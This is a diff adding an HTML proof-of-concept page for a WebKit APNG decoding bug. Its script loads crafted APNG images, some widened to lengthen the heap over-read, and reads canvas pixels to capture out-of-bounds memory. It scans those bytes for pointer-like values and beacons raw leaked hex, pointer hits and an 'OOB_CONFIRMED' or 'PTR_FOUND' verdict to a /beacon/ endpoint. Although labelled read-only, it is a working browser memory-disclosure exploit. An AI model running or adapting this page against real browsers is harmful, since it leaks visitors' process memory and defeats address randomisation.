@@ -1,0 +1,285 @@
+<!DOCTYPE html>
+<html><head><meta charset="utf-8">
+<meta http-equiv="Cache-Control" content="no-cache,no-store,must-revalidate">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>V991 — APNG 321753 official PoC gate</title>
+<style>body{background:#090b10;color:#e6edf3;font-family:ui-monospace,Menlo,monospace;padding:12px}pre{white-space:pre-wrap;word-break:break-all;font-size:12px}</style>
+</head>
+<body><pre id="out">V991 — APNG 321753 official PoC gate (read-only: no forge/no deref/no spray)</pre>
+<script>
+'use strict';
+var O = document.getElementById('out');
+function say(s){ O.textContent += '\n' + s; }
+function qs(k,d){ try{ var m=location.search.match(new RegExp('[?&]'+k+'=([^&]+)')); return m?decodeURIComponent(m[1]):d; }catch(e){ return d; } }
+var RUN = qs('cb', 'r'+Math.floor(Math.random()*1e6));
+function bk(tag, body){
+  try{ new Image().src = '/beacon/V991-'+tag+'?d='+encodeURIComponent(String(body).slice(0,760))+'&t='+Date.now()+'&s=1'; }catch(e){}
+}
+function hx(n){ var s=n.toString(16); return s.length<2?'0'+s:s; }
+
+// ===== exact official WebKit LayoutTests resources =====
+// LayoutTests/fast/images/resources/apng-hidden-first-frame-narrow.png (64x1, RGB8, frame 1x1, fcTL after IDAT)
+var OFFICIAL64 = 'iVBORw0KGgoAAAANSUhEUgAAAEAAAAABCAIAAADhDz9AAAAACGFjVEwAAAABAAAAALQt6aAAAAAMSURBVHicY3AY4gAAGc8wAVVGXJ0AAAAaZmNUTAAAAAAAAAABAAAAAQAAAAAAAAAAAAEACgAAWn8w0AAAABBmZEFUAAAAAXicY/jPwAAAAwEBABQC0TkAAAAASUVORK5CYII=';
+// LayoutTests/fast/images/resources/apng-hidden-first-frame-offset.png (200x2, frame 40x1 at 160,1)
+var OFFICIAL_OFFSET = 'iVBORw0KGgoAAAANSUhEUgAAAMgAAAACCAIAAACSSQQbAAAACGFjVEwAAAABAAAAAcMq2TYAAAAZSURBVHicY1BwSBhFo4jqiGHAXTCKhiUCABXyLBBb1pOgAAAAGmZjVEwAAAAAAAAAKAAAAAEAAACgAAAAAQABAGQAALf7jM8AAAASZmRBVAAAAAF4nGP438AwIAgATa872USrI+8AAAAASUVORK5CYII=';
+// same bug, wider canvas (frame still 1x1 at origin, default image gray 404040) => longer heap over-read
+var WIDE256  = 'iVBORw0KGgoAAAANSUhEUgAAAQAAAAABCAIAAAC+O+cgAAAACGFjVEwAAAABAAAAALQt6aAAAAAPSURBVHjaY3AYBaNgBAMAc+HAAfZVHtsAAAAaZmNUTAAAAAAAAAABAAAAAQAAAAAAAAAAAAEACgAAWn8w0AAAABBmZEFUAAAAAXjaY/jPwAAAAwEBACr/ApUAAAAASUVORK5CYII=';
+var WIDE512  = 'iVBORw0KGgoAAAANSUhEUgAAAgAAAAABCAIAAAAn2YEhAAAACGFjVEwAAAABAAAAALQt6aAAAAAUSURBVHjaY3AYBaNgFIyCUTAiAQAJkIAQ/gHSzAAAABpmY1RMAAAAAAAAAAEAAAABAAAAAAAAAAAAAQAKAABafzDQAAAAEGZkQVQAAAABeNpj+M/AAAADAQEAKv8ClQAAAABJRU5ErkJggg==';
+var WIDE1024 = 'iVBORw0KGgoAAAANSUhEUgAABAAAAAABCAIAAADPbEtiAAAACGFjVEwAAAABAAAAALQt6aAAAAAaSURBVHja7cEBAQAAAAEg0/xfZYgqBQAAbgyaHwAulZaidwAAABpmY1RMAAAAAAAAAAEAAAABAAAAAAAAAAAAAQAKAABafzDQAAAAEGZkQVQAAAABeNpj+M/AAAADAQEAKv8ClQAAAABJRU5ErkJggg==';
+var WIDE2048 = 'iVBORw0KGgoAAAANSUhEUgAACAAAAAABCAIAAADFdtmlAAAACGFjVEwAAAABAAAAALQt6aAAAAAeSURBVHja7cEBCQAAAAKgpvV/VT9CTQEAAAAAgDsDUGoAW4Z6624AAAAaZmNUTAAAAAAAAAABAAAAAQAAAAAAAAAAAAEACgAAWn8w0AAAABBmZEFUAAAAAXjaY/jPwAAAAwEBACr/ApUAAAAASUVORK5CYII=';
+// controls
+var CTRL64      = 'iVBORw0KGgoAAAANSUhEUgAAAEAAAAABCAIAAADhDz9AAAAADElEQVR42mNgGOIAAADBAAE/ss6sAAAAAElFTkSuQmCC'; // plain 64x1 black
+var CTRL_GRAY64 = 'iVBORw0KGgoAAAANSUhEUgAAAEAAAAABCAIAAADhDz9AAAAADElEQVR42mNwGOIAABnPMAFru48xAAAAAElFTkSuQmCC'; // plain 64x1 gray 404040
+var APNG_FULL64 = 'iVBORw0KGgoAAAANSUhEUgAAAEAAAAABCAIAAADhDz9AAAAACGFjVEwAAAABAAAAALQt6aAAAAAaZmNUTAAAAAAAAABAAAAAAQAAAAAAAAAAAAEACgAAwJVcoAAAAAxJREFUeNpjcBjiAAAZzzABa7uPMQAAAABJRU5ErkJggg=='; // visible-default APNG, 64x1 gray 404040
+
+// mode 'row': frame 1x1 at origin; every x>=1 must keep the hidden default image's colour.
+// On the fixed decoder frame 0 still holds the default image (the fix only repaints the 1x1 rect),
+// so ANY x>=1 pixel that is not defaultRGB can only come from the frame's over-read.
+// mode 'offset': frame covers [fx,fx+fw) on row fy; everything before it must be the background.
+var CASES = [
+  {name:'official64',      b64:OFFICIAL64,      W:64,   H:1, mode:'row',    fx:0,   fy:0, fw:1,  fh:1, frameRGB:'ff0000', defaultRGB:'404040', official:1},
+  {name:'official_offset', b64:OFFICIAL_OFFSET, W:200,  H:2, mode:'offset', fx:160, fy:1, fw:40, fh:1, frameRGB:'ff8000', defaultRGB:'000000', official:1},
+  {name:'wide256',         b64:WIDE256,         W:256,  H:1, mode:'row',    fx:0,   fy:0, fw:1,  fh:1, frameRGB:'ff0000', defaultRGB:'404040'},
+  {name:'wide512',         b64:WIDE512,         W:512,  H:1, mode:'row',    fx:0,   fy:0, fw:1,  fh:1, frameRGB:'ff0000', defaultRGB:'404040'},
+  {name:'wide1024',        b64:WIDE1024,        W:1024, H:1, mode:'row',    fx:0,   fy:0, fw:1,  fh:1, frameRGB:'ff0000', defaultRGB:'404040'},
+  {name:'wide2048',        b64:WIDE2048,        W:2048, H:1, mode:'row',    fx:0,   fy:0, fw:1,  fh:1, frameRGB:'ff0000', defaultRGB:'404040', ext:1},
+  {name:'ctrl_plain64',    b64:CTRL64,          W:64,   H:1, mode:'row',    fx:0,   fy:0, fw:64, fh:1, frameRGB:'000000', defaultRGB:'000000', control:1},
+  {name:'ctrl_plain_gray', b64:CTRL_GRAY64,     W:64,   H:1, mode:'row',    fx:0,   fy:0, fw:64, fh:1, frameRGB:'404040', defaultRGB:'404040', control:1},
+  {name:'ctrl_apng_full',  b64:APNG_FULL64,     W:64,   H:1, mode:'row',    fx:0,   fy:0, fw:64, fh:1, frameRGB:'404040', defaultRGB:'404040', control:1}
+];
+
+var ITERS = Math.max(2, Math.min(10, parseInt(qs('it','6'),10)||6));
+var ONLY  = qs('case','');
+var ARM   = qs('arm','1') !== '0';
+var EXT   = qs('ext','0') === '1';
+
+function b64bytes(b64){
+  var bin = atob(b64), a = new Uint8Array(bin.length);
+  for (var i=0;i<bin.length;i++) a[i] = bin.charCodeAt(i);
+  return a;
+}
+function loadBlob(bytes){
+  return new Promise(function(res, rej){
+    var url;
+    try { url = URL.createObjectURL(new Blob([bytes], {type:'image/png'})); }
+    catch(e){ return rej(e); }
+    var im = new Image();
+    im.onload  = function(){ im._url = url; res(im); };
+    im.onerror = function(){ try{URL.revokeObjectURL(url);}catch(e){}; rej(new Error('load-fail')); };
+    im.src = url;
+  });
+}
+function rgb(d,w,x,y){ var i=(y*w+x)*4; return hx(d[i])+hx(d[i+1])+hx(d[i+2]); }
+function alphaAt(d,w,x,y){ return d[((y*w+x)*4)+3]; }
+function fnv(bytes){
+  var h = 0x811c9dc5 >>> 0;
+  for (var i=0;i<bytes.length;i++){ h ^= bytes[i]; h = (h * 16777619) >>> 0; }
+  return ('00000000'+h.toString(16)).slice(-8);
+}
+function isPtr(v){
+  if (v === 0n) return 0;
+  if (v >= 0x10000n && v < 0x800000000000n) return 1;
+  if (v >= 0xffff800000000000n) return 2;
+  return 0;
+}
+function ptrScan(bytes){
+  var hits = [], align, i, k;
+  for (align=0; align<8; align++){
+    for (i=align; i+8<=bytes.length; i+=8){
+      var v = 0n;
+      for (k=7;k>=0;k--) v = (v<<8n) | BigInt(bytes[i+k]);
+      if (isPtr(v)){
+        hits.push('a'+align+'@'+i+':'+v.toString(16));
+        if (hits.length >= 20) return hits;
+      }
+    }
+  }
+  return hits;
+}
+function hexBytes(bytes, off, n){
+  var s = '';
+  for (var i=off;i<Math.min(bytes.length, off+n);i++) s += hx(bytes[i]);
+  return s;
+}
+
+async function drawCase(C){
+  var c = document.createElement('canvas');
+  c.width = C.W; c.height = C.H;
+  var ctx = c.getContext('2d');
+  // NOTE: no clearRect — the official test lets uncovered pixels keep what the canvas held.
+  var im = await loadBlob(b64bytes(C.b64));
+  try { ctx.drawImage(im,0,0); }
+  finally { try{ URL.revokeObjectURL(im._url); }catch(e){} }
+  return ctx.getImageData(0,0,C.W,C.H).data;
+}
+
+var iterData = {};
+function ensure(n){ return iterData[n] || (iterData[n] = []); }
+
+async function runCase(C, it){
+  var d = await drawCase(C);
+  var R = { name:C.name, it:it, p0:'', rest:'', devN:0, devList:[], opaqueN:0, uniform:0, bytes:null, hash:'', ptr:[], leakLen:0 };
+
+  if (C.mode === 'row'){
+    var W = C.W, px = [], x, i;
+    for (x=0;x<W;x++) px.push(rgb(d,W,x,0));
+    R.p0 = px[0];
+    R.rest = W>1 ? px[1] : '';
+    for (x=1;x<W;x++){
+      if (px[x] !== R.rest){
+        R.devN++;
+        R.leakLen = x;
+        if (R.devList.length < 12) R.devList.push(x+':'+px[x]+'/a'+alphaAt(d,W,x,0));
+      }
+      if (alphaAt(d,W,x,0) === 255) R.opaqueN++;
+    }
+    R.uniform = (R.devN === 0) ? 1 : 0;
+    var bytes = [];
+    for (x=1;x<W;x++){ i=x*4; bytes.push(d[i], d[i+1], d[i+2]); }
+    R.bytes = bytes; R.hash = fnv(bytes); R.ptr = ptrScan(bytes);
+    if (C.name === 'official64' || C.control) R.full = px.join(' ');
+  } else {
+    // offset: index space; frame covers [fy*W+fx, fy*W+fx+fw)
+    var start = C.fy*C.W + C.fx, W2 = C.W, y2, x2, idx, devs2 = 0, badFrame = 0;
+    for (y2=0;y2<C.H;y2++){
+      for (x2=0;x2<W2;x2++){
+        idx = y2*W2 + x2;
+        var inFrame = (y2===C.fy) && (x2>=C.fx) && (x2<C.fx+C.fw);
+        var got = rgb(d,W2,x2,y2);
+        if (inFrame){ if (got !== C.frameRGB) badFrame++; }
+      }
+    }
+    var base = rgb(d,W2,0,0);
+    for (idx=1; idx<start; idx++){
+      if (rgb(d,W2,idx%W2, (idx/W2)|0) !== base){ devs2++; if (R.devList.length<12) R.devList.push(idx+':'+rgb(d,W2,idx%W2,(idx/W2)|0)); }
+    }
+    R.p0 = base; R.rest = base; R.badFrame = badFrame; R.devN = devs2;
+    R.uniform = (devs2===0) ? 1 : 0;
+    R.hash = '';
+  }
+  return R;
+}
+
+function caseOf(n){ for (var i=0;i<CASES.length;i++) if (CASES[i].name===n) return CASES[i]; return null; }
+
+(async function(){
+  var all = CASES.filter(function(C){ return EXT || !C.ext; });
+  bk('BOOT', RUN+'|V991 OFFICIAL APNG 321753 gate|iters='+ITERS+'|arm='+(ARM?1:0)+'|ext='+(EXT?1:0)+'|cases='+all.map(function(c){return c.name;}).join(','));
+
+  var todo = all.filter(function(C){ return (!ONLY || C.name===ONLY) && (ARM || C.control); });
+  if (!todo.length) todo = all.filter(function(C){return C.control;});
+  var loadErr = 0, fatal = 0;
+
+  for (var it=0; it<ITERS; it++){
+    for (var ci=0; ci<todo.length; ci++){
+      var C = todo[ci];
+      try{
+        var R = await runCase(C, it);
+        ensure(C.name).push(R);
+        if (C.mode === 'row'){
+          bk('IT', RUN+'|'+C.name+'#'+it+'|p0='+R.p0+'|rest='+R.rest+'|devN='+R.devN+'|opaqueN='+R.opaqueN+'|uniform='+R.uniform+'|h='+R.hash+'|ptr='+R.ptr.length);
+          if (C.name === 'official64' && R.full) bk('ROW', RUN+'|official64#'+it+'|'+R.full);
+          if (R.devList.length) bk('DEV', RUN+'|'+C.name+'#'+it+'|'+R.devList.join(';'));
+          if (R.ptr.length) bk('PTR', RUN+'|'+C.name+'#'+it+'|'+R.ptr.join(';'));
+          if (!C.control && !C.official && it===0 && R.bytes){
+            var offs=[0,768,1536,2304,3072];
+            for (var oi=0; oi<offs.length; oi++){
+              if (offs[oi] >= R.bytes.length) break;
+              bk('RAW', RUN+'|'+C.name+'#0|off='+offs[oi]+'|'+hexBytes(R.bytes, offs[oi], 192));
+            }
+          }
+        } else {
+          bk('IT', RUN+'|'+C.name+'#'+it+'|p0='+R.p0+'|devN='+R.devN+'|badFrame='+R.badFrame+'|uniform='+R.uniform);
+          if (R.devList.length) bk('DEV', RUN+'|'+C.name+'#'+it+'|'+R.devList.join(';'));
+        }
+      }catch(e){
+        loadErr++;
+        bk('IT-ERR', RUN+'|'+C.name+'#'+it+'|'+String(e&&e.message||e).slice(0,140));
+      }
+    }
+  }
+
+  var ctrlOk=0, ctrlBad=0, leakCases=0, uniformCases=0, ptrCases=0, p0badCases=0;
+  var definite=0, anomaly=0, ambiguous=0, fixedBeh=0;
+  var summary = [];
+
+  for (var name in iterData){
+    if (!Object.prototype.hasOwnProperty.call(iterData,name)) continue;
+    var arr = iterData[name];
+    if (!arr.length) continue;
+    var C = caseOf(name);
+
+    if (C.mode === 'row'){
+      var hitIters = 0, unifIters = 0, ptrIters = 0, p0badIters = 0, stableRow = 0;
+      for (var j=0;j<arr.length;j++){
+        var a = arr[j];
+        var hit = (a.p0 === C.frameRGB) && (a.devN > 0 || a.rest !== C.defaultRGB);
+        if (hit) hitIters++;
+        if (a.uniform) unifIters++;
+        if (a.ptr.length) ptrIters++;
+        if (a.p0 !== C.frameRGB) p0badIters++;
+      }
+      if (arr.length > 1 && arr[0].hash && arr.every(function(z){return z.hash===arr[0].hash;})) stableRow = 1;
+      if (C.control){
+        // a control covers the whole canvas: uniform + expected p0 is success (opaque is normal)
+        if (unifIters===arr.length && p0badIters===0) ctrlOk++; else ctrlBad++;
+      } else {
+        for (var q=0;q<arr.length;q++){
+          var z = arr[q];
+          if (z.p0 !== C.frameRGB) continue;
+          if (z.devN > 0) definite++;                       // varying pixels at x>=1: conclusive
+          else if (z.rest === C.defaultRGB) fixedBeh++;     // exactly the default image: fixed shape
+          else if (z.rest === '000000') ambiguous++;        // transparent: hidden default not painted
+          else anomaly++;                                   // other uniform value: filler over-read
+        }
+        if (p0badIters===arr.length) p0badCases++;
+      }
+      if (ptrIters) ptrCases++;
+      summary.push(name+'|'+(C.control?'ctrl':'bug')+'|p0='+arr[0].p0+'|def='+C.defaultRGB+'|p0bad='+p0badIters+'/'+arr.length
+                   +'|hit='+hitIters+'/'+arr.length+'|uniform='+unifIters+'/'+arr.length
+                   +'|opaque0='+arr[0].opaqueN+'|rest='+arr[0].rest+'|hStable='+stableRow+'|ptr='+ptrIters);
+      bk('SUM', RUN+'|'+name+'|'+(C.control?'ctrl':'bug')+'|p0='+arr[0].p0+'|def='+C.defaultRGB+'|p0bad='+p0badIters+'/'+arr.length
+                +'|hit='+hitIters+'/'+arr.length+'|uniform='+unifIters+'/'+arr.length
+                +'|opaque0='+arr[0].opaqueN+'|rest='+arr[0].rest+'|hStable='+stableRow+'|ptr='+ptrIters);
+    } else {
+      // offset geometry: fixed decoder paints only [fx,fx+fw) on row fy and leaves the rest as the
+      // hidden default image; the vulnerable one paints the frame at the origin and walks to the
+      // canvas width, so either the frame region is wrong (badFrame) or the background is not
+      // uniform (devN).
+      var bugIters=0, fixedIters=0;
+      for (var m=0;m<arr.length;m++){
+        var bug = (arr[m].badFrame > 0) || (arr[m].devN > 0);
+        if (bug) bugIters++; else fixedIters++;
+      }
+      if (bugIters) leakCases++;
+      if (fixedIters===arr.length) uniformCases++;
+      summary.push(name+'|offset|p0='+arr[0].p0+'|bugIters='+bugIters+'/'+arr.length+'|fixedIters='+fixedIters+'|badFrame='+arr[0].badFrame+'|devN='+arr[0].devN);
+      bk('SUM', RUN+'|'+name+'|offset|p0='+arr[0].p0+'|bugIters='+bugIters+'/'+arr.length+'|fixedIters='+fixedIters+'|badFrame='+arr[0].badFrame+'|devN='+arr[0].devN);
+    }
+  }
+
+  var verdict;
+  if (ctrlBad>0 || (ctrlOk===0 && !ONLY)) verdict = 'INVALID_ORACLE';
+  else if (ptrCases>0) verdict = 'PTR_FOUND';
+  else if (definite>0) verdict = 'OOB_CONFIRMED';
+  else if (anomaly>0) verdict = 'OOB_LIKELY';
+  else if (ambiguous>0) verdict = 'AMBIGUOUS_NO_DEFAULT';
+  else if (fixedBeh>0) verdict = 'FIXED_BEHAVIOUR';
+  else verdict = 'NO_RESULT';
+
+  bk('VERDICT', RUN+'|verdict='+verdict+'|definite='+definite+'|anomaly='+anomaly+'|ambiguous='+ambiguous
+            +'|fixedBeh='+fixedBeh+'|ptrCases='+ptrCases+'|ctrlOk='+ctrlOk+'|ctrlBad='+ctrlBad
+            +'|p0badCases='+p0badCases+'|loadErr='+loadErr+'|fatal='+fatal);
+  bk('DONE', RUN+'|complete|iters='+ITERS+'|verdict='+verdict);
+
+  say('\nV991 complete. verdict='+verdict);
+  say('definite='+definite+' anomaly='+anomaly+' ambiguous='+ambiguous+' fixedBeh='+fixedBeh
+      +' ptrCases='+ptrCases+' ctrlOk='+ctrlOk+' ctrlBad='+ctrlBad+' loadErr='+loadErr);
+  say(summary.join('\n'));
+  say('read-only gate: no forge/deref/spray/scan.');
+})().catch(function(e){
+  bk('FATAL', RUN+'|'+String(e&&e.message||e).slice(0,180));
+  say('fatal '+e);
+});
+</script>
+</body></html>
